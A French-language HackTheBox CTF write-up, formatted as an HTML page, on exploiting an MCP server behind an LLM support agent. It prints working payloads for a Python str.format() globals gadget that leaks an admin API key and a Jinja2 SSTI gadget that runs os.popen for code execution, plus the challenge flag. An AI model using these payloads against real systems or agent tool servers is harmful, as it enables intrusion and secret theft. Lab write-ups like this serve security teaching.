@@ -1,0 +1,624 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — Yen Vault Oracle</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">IA / LLM · MCP Server · SSTI</div>
+    <h1>Yen Vault <span class="hl">Oracle</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>HackTheBox</strong></span>
+      <span class="meta-item">Category <strong>AI / MCP Server Exploitation</strong></span>
+      <span class="meta-item">Cible <strong>http://154.57.164.65:35892/ (/mcp)</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      Le <strong>Yen Vault Oracle</strong> est un serveur <strong>MCP</strong> (Model Context Protocol)
+      exposant un agent de support de « vault » : prompts (<code>vault_support_agent</code>,
+      <code>dispute_resolution</code>), ressources (<code>vault://status</code>, <code>vault://tickets</code>,
+      <code>vault://kb/{article_id}</code>) et outils. Un agent <em>STANDARD</em> peut configurer des
+      gabarits de réponse et répondre aux tickets ; une action <em>ADMIN</em> (<code>publish_kb_article</code>)
+      exige l'<strong>ADMIN_API_KEY</strong> secrète. Objectif : passer de STANDARD à ADMIN, puis obtenir
+      une exécution de code pour lire le flag.
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    La compromission enchaîne deux primitives d'injection côté serveur sur un agent LLM outillé par MCP.
+    Pas de faille mémoire : tout repose sur deux moteurs de template mal cloisonnés — d'abord un
+    <strong>str.format()</strong> appliqué aux objets de données (format-string injection), puis un rendu
+    <strong>Jinja2</strong> du contenu KB publié par l'admin (SSTI).
+  </p>
+
+  <ol class="step-list">
+    <li><strong>Format-string injection</strong> — <code>set_response_template</code> + <code>respond_to_ticket</code>
+        rendent les placeholders via <code>str.format()</code> sur des objets (<code>sqlite3.Row</code>,
+        <code>uuid.UUID</code>). Un gadget de globals permet de lire l'<code>ADMIN_API_KEY</code> du module.</li>
+    <li><strong>SSTI Jinja2 → RCE</strong> — avec la clé admin, <code>publish_kb_article</code> stocke un article
+        dont <code>vault://kb/{id}</code> rend le contenu via Jinja2 : exécution de code, puis lecture du flag
+        via <code>/readflag</code> (SUID root).</li>
+  </ol>
+
+  <div class="callout info">
+    <span class="callout-icon">🧭</span>
+    <span>Le nom du flag résume la kill-chain : <strong>f0rm4tt3d</strong> (le <code>str.format()</code>
+    détourné) → <strong>r3nd3r3d</strong> (le rendu Jinja2 détourné) → <strong>4ll&nbsp;th3&nbsp;w4y</strong>
+    (jusqu'à l'exécution de code et au flag).</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECON ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <p>
+    Énumération du serveur MCP via <code>tools/list</code> et la liste des ressources. La surface distingue
+    des outils <strong>STANDARD</strong> (accessibles) et <strong>ADMIN</strong> (protégés par
+    <code>admin_api_key</code>).
+  </p>
+
+  <h3>Surface MCP</h3>
+
+<div class="code-block"><span class="comment"># Prompts</span>
+vault_support_agent, dispute_resolution
+
+<span class="comment"># Resources</span>
+vault://status
+vault://tickets
+vault://tickets/{ticket_id}
+vault://kb/{article_id}
+
+<span class="comment"># Tools</span>
+respond_to_ticket(ticket_id, template_name, message)
+update_ticket_status(ticket_id, status)
+set_response_template(template_name, template_content)     <span class="comment">&lt;-- STANDARD</span>
+publish_kb_article(admin_api_key, article_id, content)     <span class="comment">&lt;-- ADMIN</span></div>
+
+  <h3>Données observées</h3>
+
+  <p>Tickets listés via <code>vault://tickets</code> :</p>
+
+<div class="code-block">TKT-P9X1  <span class="comment">(Open)</span>
+TKT-A3F9  <span class="comment">(Open)</span>
+TKT-K7B2  <span class="comment">(In Progress)</span>
+TKT-R2E5  <span class="comment">(Resolved)</span>
+TKT-M4D6  <span class="comment">(Pending)</span></div>
+
+  <p>
+    Profil agent courant : <strong>Operator Seven</strong> (<code>vault_support_7</code>), département
+    <em>Citizen Relations</em>, clearance <strong>Standard</strong>.
+  </p>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Fausse piste écartée : <code>vault://kb/{article_id}</code> n'est <strong>pas</strong> un LFI /
+    traversal — la valeur est décodée puis passée dans un lookup contrôlé, qui renvoie simplement
+    « article not found ».</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ VULN ══ -->
+  <h2 class="w2">Vulnérabilité</h2>
+
+  <p><strong>Deux moteurs de template non cloisonnés</strong>, à deux niveaux de la chaîne :</p>
+
+  <ol class="step-list">
+    <li><strong>str.format() sur objets de confiance</strong> — <code>set_response_template</code> accepte des
+        placeholders <code>{ticket[field]}</code>, <code>{agent[field]}</code>, <code>{message}</code>,
+        <code>{timestamp}</code>, <code>{request_id}</code> rendus par <code>str.format()</code>. On peut donc
+        naviguer dans les attributs des objets passés et atteindre les <em>globals</em> d'un module.</li>
+    <li><strong>Rendu Jinja2 du contenu KB</strong> — <code>publish_kb_article</code> (ADMIN) stocke un article
+        dont <code>vault://kb/{id}</code> rend le contenu via <strong>Jinja2</strong> sans sandbox, soit un
+        SSTI exploitable en RCE.</li>
+  </ol>
+
+  <p>
+    Aucune séparation données / instructions : les objets <code>sqlite3.Row</code> et <code>uuid.UUID</code>
+    deviennent des points de pivot vers <code>sys.modules</code>, et le contenu publié est évalué au lieu
+    d'être échappé.
+  </p>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT 1 ══ -->
+  <h2 class="w3">Exploitation — Étape 1 : format-string injection</h2>
+  <h3>Sonde des objets rendus</h3>
+
+  <p>
+    Un template sonde révèle les types réellement injectés dans le rendu de <code>respond_to_ticket</code> :
+  </p>
+
+<div class="code-block"><span class="comment"># set_response_template puis respond_to_ticket</span>
+template = <span class="string">"AG={agent}||TK={ticket}||RID={request_id}||TS={timestamp}"</span>
+
+<span class="comment"># Résultat :</span>
+agent      = sqlite3.Row
+ticket     = sqlite3.Row
+request_id = uuid.UUID
+timestamp  = ISO str</div>
+
+  <h3>Dump des lignes DB — insuffisant</h3>
+
+  <p>
+    On peut lire toutes les colonnes de <code>{agent[..]}</code> / <code>{ticket[..]}</code>, mais aucune ne
+    contient de secret :
+  </p>
+
+<div class="code-block"><span class="comment"># Ligne agent = 6 colonnes, pas de clé</span>
+0 = <span class="number">1</span>                 <span class="comment">(id)</span>
+1 = vault_support_7
+2 = Operator Seven
+3 = Citizen Relations
+4 = Standard
+5 = last_active
+
+<span class="comment"># Ligne ticket (TKT-A3F9) : id, ticket_id, citizen_id, agent_id,</span>
+<span class="comment"># priority, category, subject, description, status, created, updated</span>
+<span class="comment"># => données opérationnelles uniquement, aucun ADMIN_API_KEY</span></div>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Piège : les indices négatifs sont interprétés comme des clés chaîne —
+    <code>{agent[-4]}</code> → clé <code>"-4"</code> → <code>sqlite3.Row</code> « No item with that key » qui
+    avorte tout le rendu. N'utiliser que des indices positifs <code>{agent[0..n]}</code> ou les noms exacts
+    de colonnes.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT 2 ══ -->
+  <h2 class="w4">Exploitation — Étape 2 : fuite de l'ADMIN_API_KEY</h2>
+  <h3>Pivot vers les globals du module</h3>
+
+  <p>
+    Les colonnes DB ne suffisent pas : on remonte depuis <code>uuid.UUID</code> vers les <em>globals</em> du
+    module <code>uuid</code>, puis vers <code>sys.modules</code>. L'environnement ne contient pas la clé, mais
+    une globale du module serveur la porte :
+  </p>
+
+<div class="code-block"><span class="comment"># os.environ via uuid.UUID (échec : la clé n'y est pas)</span>
+{request_id.__class__.__init__.__globals__[os].environ[KEY]}
+
+<span class="comment"># globale du module mcp_server (succès)</span>
+{request_id.__class__.__init__.__globals__[sys].modules[mcp_server].ADMIN_API_KEY}
+<span class="comment"># -> ADMIN_API_KEY = 1200b8deff72ac552ad398f302d3ab01</span></div>
+
+  <p>Dump des globales du module serveur, qui confirme l'architecture (KB file-based, DB SQLite) :</p>
+
+<div class="code-block">KNOWLEDGE_BASE_DIR = <span class="string">'vault_kb'</span>      <span class="comment"># KB file-based</span>
+DB_PATH            = <span class="string">'db/vault.db'</span>
+CURRENT_AGENT_ID   = <span class="number">1</span>
+ADMIN_API_KEY      = 1200b8deff72ac552ad398f302d3ab01
+<span class="comment"># pas de globale FLAG</span></div>
+
+  <div class="callout info">
+    <span class="callout-icon">🔁</span>
+    <span>L'<code>ADMIN_API_KEY</code> est <strong>régénérée à chaque redémarrage</strong> du serveur
+    (ex. après crash : <code>c784e1f5e128f3eedcb2552e48a2df92</code>). Il faut la refuir après tout restart
+    avant de l'utiliser.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT 3 ══ -->
+  <h2 class="w1">Exploitation — Étape 3 : SSTI Jinja2 → RCE</h2>
+  <h3>Rendu KB = Jinja2</h3>
+
+  <p>
+    Avec la clé admin, <code>publish_kb_article</code> stocke un article et <code>vault://kb/{id}</code> en
+    rend le contenu. Une sonde confirme un moteur <strong>Jinja2</strong> non sandboxé :
+  </p>
+
+<div class="code-block"><span class="comment"># publish_kb_article(admin_api_key, article_id, content) puis lecture vault://kb/{id}</span>
+PROBE[{{7*7}}]  ->  PROBE[<span class="number">49</span>]
+
+<span class="comment"># SSTI -> RCE</span>
+{{ cycler.__init__.__globals__.__builtins__.__import__(<span class="string">'os'</span>).popen(<span class="string">'CMD'</span>).read() }}</div>
+
+  <h3>Récupération du flag</h3>
+
+  <p>
+    Le payload donne un shell dans le contexte <code>www</code>. Le binaire <code>/readflag</code> est
+    <strong>SUID root</strong> (<code>-rwsr-sr-x</code>) et lit <code>/root/flag.txt</code> :
+  </p>
+
+<div class="code-block"><span class="comment"># via le SSTI : exécuter /readflag</span>
+{{ cycler.__init__.__globals__.__builtins__.__import__(<span class="string">'os'</span>).popen(<span class="string">'/readflag'</span>).read() }}
+<span class="comment"># -rwsr-sr-x /readflag (SUID root) -> /root/flag.txt -> FLAG</span></div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé de la kill-chain</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>Reconnaissance</td>
+      <td><span class="badge blue">MCP tools/list + resources</span></td>
+      <td>Surface STANDARD vs ADMIN, tickets, agent</td>
+    </tr>
+    <tr>
+      <td>Format-string</td>
+      <td><span class="badge blue">str.format() sur sqlite3.Row / uuid.UUID</span></td>
+      <td>Navigation dans les objets vers les globals</td>
+    </tr>
+    <tr>
+      <td>Fuite clé</td>
+      <td><span class="badge blue">gadget sys.modules[mcp_server]</span></td>
+      <td>ADMIN_API_KEY exfiltrée (régénérée au restart)</td>
+    </tr>
+    <tr>
+      <td>SSTI / RCE</td>
+      <td><span class="badge blue">Jinja2 non sandboxé — publish_kb_article</span></td>
+      <td>{{7*7}}&rarr;49, puis cycler gadget &rarr; os.popen</td>
+    </tr>
+    <tr>
+      <td>Flag</td>
+      <td><span class="badge green">/readflag SUID root</span></td>
+      <td>Lecture de /root/flag.txt</td>
+    </tr>
+  </table>
+
+  <!-- ══ FLAG ══ -->
+  <div class="flag-box">
+    <div class="flag-label">✓ Flag capturé</div>
+    <div class="flag-value">HTB{<span class="word">f0rm4tt3d_r3nd3r3d_4ll_th3_w4y</span>}</div>
+  </div>
+
+  <hr>
+
+</div>
+</body>
+</html>
